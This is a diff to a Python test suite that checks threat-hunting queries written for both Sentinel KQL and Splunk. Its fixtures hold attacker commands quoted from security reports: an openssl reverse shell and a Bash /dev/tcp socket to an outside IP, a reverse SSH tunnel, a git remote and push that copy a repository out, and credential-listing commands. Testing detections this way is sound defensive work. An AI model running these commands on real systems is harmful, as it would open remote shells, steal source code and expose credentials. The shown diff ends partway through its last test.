@@ -1058,8 +1058,11 @@ class TwinHuntTests(unittest.TestCase):
         # Grouping by a hash a sensor may leave empty would pool every unhashed file into one key,
         # and three web servers writing any PHP file in 15 minutes would match.
         self.assertIn('iff(isnotempty(SHA256), SHA256, strcat("name:", tolower(FileName)))', k)
+        # The test read "none" alone until 2026-12-12: file_hash is a field the data model fills
+        # with the word "unknown" (MissingValueTests gives the source), so "none" never came and
+        # every unhashed file shared one key.
         self.assertIn('fillnull_value="none"', s)
-        self.assertIn('key = if(file_hash="none", "name:" . lower(file_name), file_hash)', s)
+        self.assertIn('key = if(file_hash="none" OR file_hash="unknown", "name:" . lower(file_name), file_hash)', s)
 
     def test_the_families_and_ranges_of_h_agt_066_are_the_same(self):
         # Elastic's ES|QL hunt (2026-11-13): six user-agent prefixes in five families, and the
@@ -1488,6 +1491,309 @@ class TwinHuntTests(unittest.TestCase):
                      ".cs_sock_812", "99-cs-persist.rules", "99cs-update", "WindowsUpdate.exe", "WindowsUpdate.lnk",
                      "cs-update.service", "cs-user-update.service", "cs-daemon", "99-cs-update"):
             self.assertTrue(any(name.lower().startswith(p.lower()) for p in prefixes), name)
+
+    # ----- H-AGT-085 to H-AGT-090, added 2026-12-12 from reporting of 2026-12-02 to 2026-12-10 -----
+
+    def test_h_agt_085_reads_the_commands_unit_42_s_file_gives_and_names_the_host(self):
+        # The three commands are the ones Unit 42's note (2026-12-05) quotes from the /index.md it
+        # found on 531 domains. Each expression is taken from the query files and run here.
+        k, s = self.kql["H-AGT-085"], self.spl["H-AGT-085"]
+        add, host = re.findall(r'extract\(@"([^"]+)", [12], (?:ProcessCommandLine|RemoteUrl)\)', k)[::2]
+        push = re.search(r'Remote = extract\(@"([^"]+)", 1, ProcessCommandLine\)\n\| project PushTime', k).group(1)
+        self.assertEqual(k.count('extract(@"%s"' % add), 2)
+        spl_add, spl_push, spl_host = re.findall(r'rex field=\w+ "([^"]+)"', s)
+        self.assertEqual((self._twin_rx(spl_add), self._twin_rx(spl_push), self._twin_rx(spl_host)), (add, push, host))
+
+        def read(cmd):
+            m = re.search(add, cmd)
+            if m:
+                h = re.search(host, m.group(2))
+                return ("add", m.group(1), h.group(1).lower() if h else None)
+            m = re.search(push, cmd)
+            whole = "--all" in cmd.lower() or "--tags" in cmd.lower()
+            return ("push", m.group(1), whole) if m else None
+
+        for cmd, want in (
+                ("git remote add backup https://backup@gitcopies.com/team/billing-api.git", ("add", "backup", "gitcopies.com")),
+                ("git push backup --all", ("push", "backup", True)),
+                ("git push backup --tags", ("push", "backup", True)),
+                ("git push --all backup", ("push", "backup", True)),
+                ("git -C /work/app push backup --tags", ("push", "backup", True)),
+                ("git push origin main", ("push", "origin", False)),
+                ('"C:\\Program Files\\Git\\cmd\\git.exe" remote add -f mirror "https://tok@Git.Example.org/x.git"', ("add", "mirror", "git.example.org")),
+                ("git remote add origin git@github.com:org/repo.git", ("add", "origin", "github.com")),
+                ("git remote add up ssh://git@host.example:2222/r.git", ("add", "up", "host.example")),
+                ("git remote add plain https://github.com/org/repo", ("add", "plain", "github.com")),
+                # No host to name: a local path on either system, and host:path with no user.
+                ("git remote add local /srv/git/x.git", ("add", "local", None)),
+                ("git remote add local ..\\x", ("add", "local", None)),
+                ("git remote add w C:\\repos\\x", ("add", "w", None)),
+                ("git remote add bare host.example:r.git", ("add", "bare", None)),
+                ("git status", None)):
+            self.assertEqual(read(cmd), want, cmd)
+        # A push is kept only when it asks for every branch or every tag, on both platforms.
+        self.assertIn('| where ProcessCommandLine contains "--all" or ProcessCommandLine contains "--tags"', k)
+        self.assertIn('isnotnull(push_name) AND (like(cmd, "%--all%") OR like(cmd, "%--tags%")), "push"', s)
+        # An add with no host is dropped on both, before it can be paired.
+        self.assertIn("| where isnotempty(Remote) and isnotempty(RemoteHost)", k)
+        self.assertIn('isnotnull(add_name) AND isnotnull(add_host), "add"', s)
+        # The destination the file names is marked on both, the domain and its subdomains only,
+        # and it is the row iocs.csv carries.
+        self.assertIn('RemoteHost == "gitcopies.com" or RemoteHost endswith ".gitcopies.com"', k)
+        self.assertIn('remote_host="gitcopies.com" OR like(remote_host, "%.gitcopies.com")', s)
+        with open(IOCS, newline="") as fh:
+            self.assertIn(("domain", "gitcopies.com"), {(r["type"], r["value"]) for r in csv.DictReader(fh)})
+        # The command stands in quotation marks, so it is written as Unit 42 prints it, address
+        # defanged. Both files had the scheme rewritten to https:// inside the marks.
+        raw = read_asset("hunting.kql")
+        start = raw.index("// --- H-AGT-085")
+        comment = re.sub(r"\n// ", " ", raw[start:raw.index("let adds", start)])
+        description = next(keys["description"] for _f, name, keys in splunk_searches() if name.startswith("H-AGT-085 "))
+        for text in (comment, description):
+            self.assertIn('"git remote add backup hxxps[:]//backup@gitcopies[.]com/team/{projectname}.git"', text)
+            self.assertNotIn("https://backup@", text)
+
+    # CrowdStrike's 2026-12-07 report, as a sensor would show each command under the CAS server's
+    # Java process: the two it prints in full, and one line for each tool it names. The report
+    # prints the key install, which carries the name blackfyre; of the third intrusion it says only
+    # that "An executed command contained the token KANAL-TEST-blackfyre", so that line is made up
+    # around the token.
+    CAS_COMMANDS = (
+        ("sh -c /bin/bash -i < /tmp/.x2 2>&1 | openssl s_client -quiet -connect 84.75.40.95:8444 > /tmp/.x2 2>/dev/null",
+         "openssl s_client connection"),
+        ("busybox ssl_client -s3 -n 84.75.40.95", "BusyBox ssl_client"),
+        ("bash -c echo > /dev/tcp/84.75.40.95/443", "Bash /dev/tcp socket"),
+        ("sh -c grep -q blackfyre /home/tomcat/.ssh/authorized_keys 2>/dev/null", "blackfyre identifier"),
+        ("sh -c echo KANAL-TEST-blackfyre", "blackfyre identifier"),
+        ("sh -c chmod 600 /home/tomcat/.ssh/authorized_keys", "SSH authorized_keys touched"),
+        ("ssh -i /home/tomcat/.ssh/tun -N -R 127.0.0.1:2223:127.0.0.1:22 -p 443 -o StrictHostKeyChecking=no "
+         "-o UserKnownHostsFile=/dev/null -o ProxyCommand='nc -X connect -x 10.0.0.9:8080 %h %p' root@84.75.40.95",
+         "reverse SSH tunnel"),
+        ("jshell /tmp/d.jsh", "JShell"),
+        ("jar tf /opt/cas/webapps/cas.war", "archive listing with jar tf"),
+        ("python3 -c import base64,sys; print(1)", "Python one-liner"),
+        # Ordinary work under a Java server, and the near misses of each test.
+        ('rsync -r -e "ssh -o StrictHostKeyChecking=no" build/ deploy@host:/srv/app', None),
+        ("mysql --ssl-client-cert=/etc/ssl/c.pem -u app", None),
+        ("java -Dssl.client.auth=required -jar worker.jar", None),
+        ("openssl s_client -help", None),
+        ("python3 manage.py migrate", None),
+        ("jar cf app.jar -C classes .", None),
+        ("blackfire agent --version", None),
+    )
+
+    def test_h_agt_086_names_each_command_crowdstrike_saw_under_the_cas_process(self):
+        k, s = self.kql["H-AGT-086"], self.spl["H-AGT-086"]
+        one_liner = re.search(r'Cmd matches regex @"([^"]+)", "Python one-liner"', k).group(1)
+        self.assertIn('match(cmd, "%s"), "Python one-liner"' % one_liner, s)
+
+        def signal(cmd):
+            c = cmd.lower()
+            if "blackfyre" in c:
+                return "blackfyre identifier"
+            if "ssl_client" in c:
+                return "BusyBox ssl_client"
+            if "s_client" in c and "-connect" in c:
+                return "openssl s_client connection"
+            if "/dev/tcp/" in c:
+                return "Bash /dev/tcp socket"
+            if "authorized_keys" in c:
+                return "SSH authorized_keys touched"
+            if "ssh" in c and " -R " in cmd and ("proxycommand" in c or "stricthostkeychecking=no" in c):
+                return "reverse SSH tunnel"
+            if "jshell" in c:
+                return "JShell"
+            if "jar tf" in c:
+                return "archive listing with jar tf"
+            return "Python one-liner" if re.search(one_liner, c) else None
+
+        # The first filter on each platform lets through what the signals read.
+        stems = {v.lower() for v in re.findall(r'ProcessCommandLine contains "([^"]+)"', k)}
+        self.assertEqual(len(stems), 10)
+        self.assertEqual({v.lower() for v in re.findall(r'Processes\.process="\*([^"*]+)\*"', s)}, stems)
+        signals = set()
+        for cmd, want in self.CAS_COMMANDS:
+            self.assertEqual(signal(cmd), want, cmd)
+            if want:
+                signals.add(want)
+                self.assertTrue(any(stem in cmd.lower() for stem in stems), cmd)
+        # Each platform names the same nine signals, in the order the function above tests them:
+        # the identifier first, so the key install that carries it is listed under the name.
+        order = ["blackfyre identifier", "BusyBox ssl_client", "openssl s_client connection", "Bash /dev/tcp socket",
+                 "SSH authorized_keys touched", "reverse SSH tunnel", "JShell", "archive listing with jar tf", "Python one-liner"]
+        self.assertEqual(signals, set(order))
+        for text in (k, s):
+            found = [m for m in re.findall(r'"([^"]+)"', text[text.index("ase("):]) if m in order]
+            self.assertEqual(found[:9], order)
+        self.assertIn("Signals = make_set(Signal)", k)
+        # Each test as the two platforms write it. The tunnel's -R keeps its case on both, and an
+        # underscore is not handed to like(), where it would stand for any one character.
+        for kql_test, spl_test in (
+                ('Cmd contains "blackfyre", "blackfyre identifier"', 'like(cmd, "%blackfyre%"), "blackfyre identifier"'),
+                ('Cmd contains "ssl_client", "BusyBox ssl_client"', 'match(cmd, "ssl_client"), "BusyBox ssl_client"'),
+                ('Cmd contains "s_client" and Cmd contains "-connect"', 'match(cmd, "s_client") AND like(cmd, "%-connect%")'),
+                ('Cmd contains "/dev/tcp/"', 'like(cmd, "%/dev/tcp/%")'),
+                ('Cmd contains "authorized_keys"', 'match(cmd, "authorized_keys")'),
+                ('Cmd contains "ssh" and ProcessCommandLine contains_cs " -R "', 'like(cmd, "%ssh%") AND match(process, " -R ")'),
+                ('(Cmd contains "proxycommand" or Cmd contains "stricthostkeychecking=no")',
+                 '(like(cmd, "%proxycommand%") OR like(cmd, "%stricthostkeychecking=no%"))'),
+                ('Cmd contains "jshell"', 'like(cmd, "%jshell%")'),
+                ('Cmd contains "jar tf"', 'like(cmd, "%jar tf%")')):
+            self.assertIn(kql_test, k)
+            self.assertIn(spl_test, s)
+        self.assertNotRegex(s, r'like\(cmd, "[^"]*_')
+        # The parents: Java by name, Tomcat's service binary by prefix, on both platforms.
+        self.assertIn('InitiatingProcessFileName in~ ("java", "java.exe", "jspawnhelper") or InitiatingProcessFileName startswith "tomcat"', k)
+        self.assertIn('(Processes.parent_process_name IN ("java","java.exe","jspawnhelper") OR Processes.parent_process_name="tomcat*")', s)
+        # The identifier, the address and the file hash are the report's three rows.
+        with open(IOCS, newline="") as fh:
+            rows = {(r["type"], r["value"]) for r in csv.DictReader(fh) if r["source"].startswith("CrowdStrike 2026-12-07")}
+        self.assertEqual(rows, {("persistence_name", "blackfyre"), ("ipv4", "84.75.40.95"),
+                                ("sha256", "a69d65015a03d12c92875baf311ff000f7937089aeda55165d17fc1208dacc6b")})
+
+    def test_h_agt_087_reads_the_two_words_the_fbi_gives_and_the_site_s_own_name(self):
+        k, s = self.kql["H-AGT-087"], self.spl["H-AGT-087"]
+        self.assertIn('ClaimsPermission = iff(Ua contains "authorized" or Ua contains "security-scan", 1, 0)', k)
+        self.assertIn('claims_permission = if(like(ua, "%authorized%") OR like(ua, "%security-scan%"), 1, 0)', s)
+        # A site is tested by name only when it has one: a dot and a letter, the leading www. dropped.
+        self.assertIn('SiteName = iff(Site startswith "www.", substring(Site, 4), Site)', k)
+        self.assertIn('site_name = if(like(site, "www.%"), substr(site, 5), site)', s)
+        self.assertIn('SiteName contains "." and SiteName matches regex "[a-z]" and indexof(Ua, SiteName) != -1', k)
+        self.assertIn('like(site_name, "%.%") AND match(site_name, "[a-z]") AND like(ua, "%" . site_name . "%")', s)
+        # A claim of permission is kept whatever its spread; a copied site name only from few addresses.
+        self.assertIn("| where ClaimsPermission == 1 or Sources <= 5", k)
+        self.assertIn("| where claims_permission=1 OR sources <= 5", s)
+        # Both descriptions say R-D-AGT-011 already matches the FBI's example of a tool's own name.
+        raw = read_asset("hunting.kql")
+        start = raw.index("// --- H-AGT-087")
+        comment = re.sub(r"\n// ", " ", raw[start:raw.index("let hits", start)])
+        description = next(keys["description"] for _f, name, keys in splunk_searches() if name.startswith("H-AGT-087 "))
+        for text in (comment, description):
+            self.assertIn('"artex-auth-pentest", is already matched by R-D-AGT-011', text)
+        rule = re.search(r"^\[R-D-AGT-011 .*?(?=^\[|\Z)", read_asset("splunk-savedsearches.conf"), re.S | re.M).group(0)
+        self.assertRegex("artex-auth-pentest", re.search(r'match\(lower\(http_user_agent\), "([^"]+)"\)', rule).group(1))
+
+    def test_h_agt_088_reads_both_sign_in_tables_for_the_window_its_title_names(self):
+        k, s = self.kql["H-AGT-088"], self.spl["H-AGT-088"]
+        # Interactive and non-interactive sign-ins, each bounded and each filtered on the protocol.
+        for table in ("SigninLogs", "AADNonInteractiveUserSignInLogs"):
+            self.assertRegex(k, r"\(%s\n\s+\| where TimeGenerated > ago\(37d\)\n\s+\| where AuthenticationProtocol =~ \"deviceCode\"" % table)
+        # 30 days of history before the 7 days read: 37 on both platforms, and the split at 7.
+        self.assertIn("let used_before = codes | where TimeGenerated <= ago(7d) | distinct UserPrincipalName;", k)
+        self.assertIn('| where TimeGenerated > ago(7d) and ResultType == "0"', k)
+        self.assertIn("| where UserPrincipalName !in (used_before)", k)
+        self.assertIn("earliest=-37d@d devicecode", s)
+        self.assertIn('| where protocol="devicecode"', s)
+        self.assertIn('| eval recent = if(_time >= relative_time(now(), "-7d@d"), 1, 0)', s)
+        self.assertIn('| eval ok = if(recent=1 AND code="0", 1, 0)', s)
+        self.assertIn("count(eval(recent=0)) AS before", s)
+        self.assertIn("| where before=0 AND isnotnull(first_seen)", s)
+        self.assertIn("coalesce(authenticationProtocol, AuthenticationProtocol, 'properties.authenticationProtocol')", s)
+        # Two differences the description did not give until 2026-12-12, against the header's
+        # promise that it would: Splunk counts both lines from midnight where KQL counts from the
+        # moment it runs, and the KQL hunt lists a Location column this does not read.
+        description = next(keys["description"] for _f, name, keys in splunk_searches() if name.startswith("H-AGT-088 "))
+        self.assertIn("Locations = make_set(Location, 5)", k)
+        self.assertNotRegex(s, r"(?i)\blocation\b")
+        self.assertIn("counted from midnight (-7d@d, -37d@d) and the KQL hunt counts them from the moment it runs", description)
+        self.assertIn("the KQL hunt lists the Location column, which this does not read", description)
+
+    def test_h_agt_089_reads_the_names_and_markers_arctic_wolf_lists(self):
+        # The three ASPX names, the marker and the %TEMP%\artex_*.b64 pattern are rows of Arctic
+        # Wolf's indicator table (2026-12-02); each expression is taken from the query files.
+        k, s = self.kql["H-AGT-089"], self.spl["H-AGT-089"]
+        file_rx = re.search(r'Name matches regex @"([^"]+)"', k).group(1)
+        b64_rx = re.search(r'Cmd matches regex @"([^"]+)", "artex_ output file named in a command"', k).group(1)
+        url_rx = re.search(r'tolower\(Url\) matches regex @"([^"]+)"', k).group(1)
+        self.assertIn('match(lower(file_name), "%s")' % file_rx.replace("$", "\\z"), s)
+        self.assertIn('match(cmd, "%s"), "artex_ output file named in a command"' % b64_rx, s)
+        self.assertIn('match(lower(url), "%s")' % url_rx, s)
+        for name in ("artex_p2.aspx", "artex_sh.aspx", "artex_t.aspx", "artex_7f3a.b64"):
+            self.assertRegex(name, file_rx)
+        for name in ("artex-probe-1.txt", "myartex_p2.aspx", "artex_notes.txt", "artex_p2.aspx.bak"):
+            self.assertNotRegex(name, file_rx)
+        with open(IOCS, newline="") as fh:
+            names = {r["value"] for r in csv.DictReader(fh) if r["type"] == "file_name" and r["source"].startswith("Arctic Wolf")}
+        self.assertEqual(names, {"artex_p2.aspx", "artex_sh.aspx", "artex_t.aspx"})
+
+        def signal(cmd):
+            c = cmd.lower()
+            if "artex_probe_unset" in c:
+                return "ARTEX_PROBE_UNSET marker in a command"
+            if "===creds===" in c or "===groups===" in c:
+                return "output marker in a command"
+            return "artex_ output file named in a command" if re.search(b64_rx, c) else None
+
+        for cmd, want in (
+                ("cmd.exe /c echo ARTEX_PROBE_UNSET", "ARTEX_PROBE_UNSET marker in a command"),
+                ('powershell -nop -c "echo ===CREDS===; cmdkey /list; echo ===CREDS==="', "output marker in a command"),
+                ("cmd.exe /c net localgroup administrators & echo ===GROUPS===", "output marker in a command"),
+                ("cmd.exe /c type C:\\Windows\\Temp\\artex_ab12.b64", "artex_ output file named in a command"),
+                ('cmd.exe /c certutil -encode out.txt "C:\\Users\\app\\AppData\\Local\\Temp\\artex_q.b64"', "artex_ output file named in a command"),
+                ("cmd.exe /c dir E:\\inetpub\\app\\uploading\\artex_sh.aspx", None),
+                ("cmd.exe /c echo ===DONE===", None),
+                ("python artex_report.py --out report.b64", None)):
+            self.assertEqual(signal(cmd), want, cmd)
+            if want:
+                self.assertIn('"%s"' % want, k)
+                self.assertIn('"%s"' % want, s)
+        # The first filter on each platform lets the three kinds of command through.
+        stems = {v.lower() for v in re.findall(r'ProcessCommandLine contains "([^"]+)"', k)}
+        self.assertEqual(stems, {"artex_probe_unset", "===creds===", "===groups===", "artex_"})
+        self.assertEqual({v.lower() for v in re.findall(r'Processes\.process="\*([^"*]+)\*"', s)}, stems)
+        self.assertIn('Cmd contains "===creds===" or Cmd contains "===groups==="', k)
+        self.assertIn('like(cmd, "%===creds===%") OR like(cmd, "%===groups===%")', s)
+        # A request for one of the files, with a query string or without; not a folder of that name.
+        for url in ("/uploading/artex_sh.aspx?c=whoami", "https://www.example.com/app/artex_t.aspx", "/artex_p2.aspx"):
+            self.assertRegex(url, url_rx)
+        for url in ("/artex_docs/readme.html", "/files/artex-probe.aspx", "/a.aspx?next=/artex_x"):
+            self.assertNotRegex(url, url_rx)
+        self.assertIn('| where Url contains "/artex_"', k)
+        self.assertIn('Web.url="*/artex_*"', s)
+        # A file is read when written, on both platforms.
+        self.assertIn('| where FileName startswith "artex_"', k)
+        self.assertIn('Filesystem.file_name="artex_*" Filesystem.action IN ("created","modified")', s)
+        # One row per host whatever case a sensor or a request wrote the name in. Until 2026-12-12
+        # only the KQL web leg lower-cased it, so WEB01's file and web01's request were two rows
+        # of one signal each, under the three-signal rows the result is sorted to show first.
+        self.assertEqual(k.count("Host = tolower(DeviceName)"), 2)
+        self.assertNotRegex(k, r"Host = DeviceName\b")
+        self.assertIn("Host = tolower(coalesce(DstHostname, DstIpAddr))", k)
+        self.assertIn("| where isnotnull(signal) \\\n| eval dest = lower(dest) \\\n| stats sum(count) AS events", s)
+
+    def test_h_agt_090_reads_the_one_callback_domain_arctic_wolf_places_in_user_agents(self):
+        # Arctic Wolf's table (2026-12-02) has two callback domains and says where each was seen:
+        # *.dnslog.cn "embedded in user agents", *.oast.online "observed during command
+        # execution". The hunt reads the first in a user agent and leaves the second to
+        # R-D-AGT-016, which reads what a server reaches; reading both here would claim a
+        # placement the table does not give.
+        k, s = self.kql["H-AGT-090"], self.spl["H-AGT-090"]
+        self.assertIn('| where isnotempty(SrcIpAddr) and HttpUserAgent contains "dnslog.cn"', k)
+        self.assertIn('| where src!="none" AND src!="unknown" AND like(lower(http_user_agent), "%dnslog.cn%")', s)
+        self.assertEqual(re.findall(r'HttpUserAgent contains "([^"]+)"', k), ["dnslog.cn"])
+        self.assertEqual(re.findall(r'Web\.http_user_agent="\*([^"*]+)\*"', s), ["dnslog.cn"])
+        self.assertEqual(re.findall(r'like\(lower\(http_user_agent\), "%([^"%]+)%"\)', s), ["dnslog.cn"])
+        for text in (k, s):
+            self.assertNotIn("oast.online", text)
+        # No threshold on either platform: the description says none is applied.
+        self.assertEqual(self._thresholds(k), set())
+        self.assertEqual(self._thresholds(s), set())
+        for label in ("from a client of yours", "from an outside client"):
+            self.assertIn('"%s"' % label, k)
+            self.assertIn('"%s"' % label, s)
+        # Both descriptions quote the table's placement and say the caution about scanners is not its.
+        raw = read_asset("hunting.kql")
+        start = raw.index("// --- H-AGT-090")
+        comment = re.sub(r"\n// ", " ", raw[start:raw.index("_Im_WebSession", start)])
+        description = next(keys["description"] for _f, name, keys in splunk_searches() if name.startswith("H-AGT-090 "))
+        for text in (comment, description):
+            self.assertIn('"Out-of-band vulnerability testing callback domain embedded in user agents"', text)
+            self.assertIn("that caution is this pack's, not Arctic Wolf's", text)
+        # The domain's row carries the same placement.
+        with open(IOCS, newline="") as fh:
+            row = next(r for r in csv.DictReader(fh) if (r["type"], r["value"]) == ("domain", "dnslog.cn"))
+        self.assertIn('"Out-of-band vulnerability testing callback domain embedded in user agents"', row["context"])
+
 
 class PerimeterHuntTests(unittest.TestCase):
     """A SIEM that holds only WAF, firewall, proxy and TLS logs has to find what the indicator file
@@ -2091,6 +2397,105 @@ class StatsByNullTests(unittest.TestCase):
         self.assertEqual(listed - allowed_and_seen, set(), "allowed, but no longer grouped on unchecked: take it off the list")
 
 
+class MissingValueTests(unittest.TestCase):
+    """A Sentinel query leaves out an event with no source, destination or account by testing
+    isnotempty(). Its Splunk twin reads a CIM data model, and there the field is not null. By a
+    community reading of the CIM app's JSON (github.com/machinedatainsights/splunk-cim-reference,
+    the file for CIM 8.8.0, read 2026-12-12; not checked against a Splunk install) the data model
+    holds the word "unknown" for it. So no null test and no fillnull_value fires, and every event
+    without the value is one source named "unknown": a public address in H-AGT-062, one account
+    with every failure in H-AGT-080, one hash for every unhashed file in H-AGT-065, whose test read
+    "none". Sixteen searches, found on 2026-12-12 by following one review finding to its cause.
+    Each empty test a KQL twin makes is listed with the Splunk tests that answer it, or with the
+    reason none is needed. A search whose twin makes no such test is not changed: both sides then
+    group such events together, and the two headers say so."""
+
+    # id -> {the value the KQL twin tests for empty: the tests the Splunk search holds for it}
+    ANSWERED = {
+        "H-AGT-055": {"SourceIp": ('All_Traffic.src!="unknown"',), "Destination": ('All_Traffic.dest!="unknown"',)},
+        "H-AGT-062": {"SourceIP": ('All_Traffic.src!="unknown"',)},
+        "H-AGT-065": {"SHA256": ('if(file_hash="none" OR file_hash="unknown", "name:" . lower(file_name), file_hash)',)},
+        "H-AGT-066": {"SrcIpAddr": ('Web.src!="unknown"',)},
+        "H-AGT-069": {"DstIpAddr": ('All_Traffic.dest!="unknown"',)},
+        "H-AGT-071": {"SrcIpAddr": ('Web.src!="unknown"',), "Dst": ('Web.dest!="unknown"',)},
+        "H-AGT-077": {"SrcIpAddr": ('All_Traffic.src!="unknown"',)},
+        "H-AGT-080": {"TargetUsername": ('Authentication.user!="unknown"',)},
+        "H-AGT-087": {"HttpUserAgent": ('Web.http_user_agent!="unknown"',), "SrcIpAddr": ('Web.src!="unknown"',)},
+        "H-AGT-090": {"SrcIpAddr": ('| where src!="none" AND src!="unknown" AND',)},
+        "R-D-AGT-001": {"HttpUserAgent": ('http_user_agent="none" OR http_user_agent="unknown", "none"',)},
+        "R-B-AGT-002": {"Src": ('from datamodel=Web.Web where Web.src!="unknown" by',
+                                'from datamodel=Authentication.Authentication where Authentication.src!="unknown" by')},
+        "R-D-AGT-017": {"SrcIpAddr": ('Web.src!="unknown"',)},
+        "R-D-AGT-018": {"SrcIpAddr": ('Authentication.src!="unknown"',), "TargetUsername": ('Authentication.user!="unknown"',)},
+        "R-D-AGT-019": {"SrcIpAddr": ('Authentication.src!="unknown"',), "TargetUsername": ('Authentication.user!="unknown"',)},
+        "R-D-AGT-028": {"SrcIpAddr": ('Authentication.src!="unknown"',), "TargetUsername": ('Authentication.user!="unknown"',)},
+    }
+    # id -> {the value the KQL twin tests for empty: why the Splunk search holds no test for it}
+    NOT_NEEDED = {
+        "H-AGT-055": {"LocalIP": "a web server's own address is kept only where cidrmatch finds it in a private range, which the word is not"},
+        "H-AGT-057": {"Verb": "cut from the command line by a pattern; not a data-model field"},
+        "H-AGT-069": {"Process": "a column the KQL hunt lists; the description says the CIM network model does not carry it"},
+        "H-AGT-078": {"Process": "a column the KQL hunt lists, taken from its endpoint leg"},
+        "H-AGT-083": {"Marker": "cut from the URL by a pattern; not a data-model field", "Nonce": "the same"},
+        "H-AGT-085": {"Remote": "cut from the command line by a pattern; not a data-model field", "RemoteHost": "the same"},
+        "R-B-AGT-004": {"RemoteUrl": "a query that reads unknown matches no row of llm_api_domains.csv and goes out there"},
+        "R-D-AGT-012": {"Ioc": "the sweep matches listed values only, and the word is not one of them"},
+        "R-D-AGT-028": {"EventResultDetails": "tested with isempty, to keep a failure that gives no reason; nothing is left out by it"},
+    }
+    WORD = r'[\w.]+\s*!?=\s*"unknown"'
+
+    def test_every_empty_test_of_a_kql_twin_is_answered_or_named_with_a_reason(self):
+        kql = dict(kql_units())
+        compared = set()
+        for fname, name, keys in splunk_searches():
+            m = re.match(DETECTION_ID, name)
+            uid, search = (m.group(0) if m else name), keys["search"]
+            words = set(re.findall(self.WORD, search))
+            if uid not in kql or not re.search(r"(?<![a-z])tstats\b", search):
+                # No twin, or no data model read: nothing here should be testing for the word.
+                self.assertEqual(words, set(), f"{fname} [{uid}]")
+                continue
+            tested = set(re.findall(r"\bis(?:not)?empty\((\w+)\)", kql[uid]))
+            answered, excused = self.ANSWERED.get(uid, {}), self.NOT_NEEDED.get(uid, {})
+            self.assertEqual(tested, set(answered) | set(excused), uid)
+            self.assertEqual(set(answered) & set(excused), set(), uid)
+            for value, tests in answered.items():
+                for test in tests:
+                    self.assertIn(test, search, f"{uid}: {value}")
+            # Each header says of the searches it names that the description says so. Two of
+            # the sixteen did not: H-AGT-087 and R-D-AGT-001.
+            if answered:
+                self.assertRegex(keys["description"], r'reads (?:"none" or )?"unknown"', uid)
+            # And the other way: a test for the word that answers nothing the twin does.
+            listed = {w for tests in answered.values() for t in tests for w in re.findall(self.WORD, t)}
+            self.assertEqual(words, listed, uid)
+            compared.add(uid)
+        self.assertEqual((set(self.ANSWERED) | set(self.NOT_NEEDED)) - compared, set(), "listed, but no longer a data-model twin")
+
+    def test_each_header_names_the_searches_that_leave_the_word_out(self):
+        for fname, prefix in (("splunk-hunting.conf", "H-"), ("splunk-savedsearches.conf", "R-")):
+            head = read_asset(fname).split("\n[", 1)[0]
+            para = re.search(r"^# A value the event did not carry.*?^#$", head, re.S | re.M).group(0)
+            self.assertEqual(set(re.findall(DETECTION_ID, para)), {uid for uid in self.ANSWERED if uid.startswith(prefix)}, fname)
+            self.assertIn("not checked", para)
+
+    def test_the_header_names_every_hunt_that_reads_an_accelerated_data_model(self):
+        # The list is what tells a reader which hunts see only as far back as a summary range.
+        # H-AGT-090 was added on 2026-12-12 and left out of it the same day.
+        head = read_asset("splunk-hunting.conf").split("\n[", 1)[0]
+        para = re.search(r"^# (H-AGT-036 to H-AGT-039.*?whatever the time range says\.)", head, re.S | re.M).group(1)
+        para = re.sub(r"\n# ?", " ", para)
+        named = set(re.findall(r"H-AGT-\d{3}", para))
+        for a, b in re.findall(r"H-AGT-(\d{3}) to H-AGT-(\d{3})", para):
+            named |= {"H-AGT-%03d" % n for n in range(int(a), int(b) + 1)}
+        spl = {re.match(DETECTION_ID, name).group(0): keys["search"]
+               for fname, name, keys in splunk_searches() if fname == "splunk-hunting.conf"}
+        reading = {uid for uid, s in spl.items() if re.search(r"(?<![a-z])tstats\b", s)}
+        self.assertEqual(named, reading)
+        for uid in reading:
+            self.assertEqual(len(re.findall(r"(?<![a-z])tstats\b", spl[uid])), spl[uid].count("tstats summariesonly=true"), uid)
+
+
 class FileEventActionTests(unittest.TestCase):
     """Three detections titled as a file being WRITTEN read file events of every kind, deletions
     included: R-D-AGT-026 and H-AGT-031 (found by review in pull request 72) and H-AGT-039 (found by
@@ -2118,6 +2523,29 @@ class FileEventActionTests(unittest.TestCase):
         self.assertEqual(sorted(untested - set(self.ANY_FILE_ACTION)), [], "file events read with no action test")
         self.assertEqual(sorted(set(self.ANY_FILE_ACTION) - untested), [], "now tests the action: take it off the list")
 
+    def test_a_rename_the_splunk_side_does_not_read_is_said_in_its_description(self):
+        # The KQL side reads FileRenamed. The CIM Filesystem model has no rename among the values
+        # of its action (acl_modified, created, deleted, modified, read, in the CIM 8.8.0 reference
+        # MissingValueTests names), and Sysmon logs event 11 "when a file is created or
+        # overwritten" (Microsoft's Sysmon page, read 2026-12-12). H-AGT-039 said so; five hunts
+        # written after it and the two Sysmon searches did not, against the header's promise that
+        # a difference Splunk forces is in the description.
+        kql = dict(kql_units())
+        checked = set()
+        for _fname, name, keys in splunk_searches():
+            m = re.match(DETECTION_ID, name)
+            if not m or "FileRenamed" not in kql.get(m.group(0), ""):
+                continue
+            if 'Filesystem.action IN ("created","modified")' in keys["search"]:
+                self.assertIn("The CIM Filesystem model has no rename action", keys["description"], m.group(0))
+            else:
+                self.assertIn("EventCode=11", keys["search"], m.group(0))
+                self.assertIn('"when a file is created or overwritten"', keys["description"], m.group(0))
+                self.assertIn("reads as FileRenamed, may not be seen here", keys["description"], m.group(0))
+            checked.add(m.group(0))
+        self.assertEqual(checked, {"H-AGT-039", "H-AGT-040", "H-AGT-056", "H-AGT-065", "H-AGT-070", "H-AGT-084", "H-AGT-089",
+                                   "R-D-AGT-013"})
+
 
 class CallbackServiceListTests(unittest.TestCase):
     """R-D-AGT-016 is one rule written for both platforms, and its list of callback, paste and
@@ -2132,6 +2560,20 @@ class CallbackServiceListTests(unittest.TestCase):
         self.assertGreater(len(kql_names), 6)
         self.assertIn("ntfy.sh", kql_names)
         self.assertEqual(spl_names, kql_names)
+
+    def test_every_service_the_indicator_file_sends_to_this_rule_is_on_its_list(self):
+        # A domain row whose action is "alert from servers only" names a legitimate service that
+        # is kept out of the indicator sweep and out of every block list; R-D-AGT-016 is the only
+        # rule that reads it. oast.online (Arctic Wolf 2026-12-02) was added to the file and to
+        # the rule in one change; a row added without the rule would be read by nothing.
+        kql = re.search(r"^name: R-D-AGT-016 .*?(?=^---$|\Z)", read_asset("sentinel-rules.yaml"), re.S | re.M).group(0)
+        watched = set(re.findall(r'RemoteUrl has "([^"]+)"', kql))
+        with open(IOCS, newline="") as fh:
+            sent = {r["value"] for r in csv.DictReader(fh)
+                    if r["type"] == "domain" and r["action"].startswith("alert from servers only")}
+        self.assertGreaterEqual(len(sent), 4)
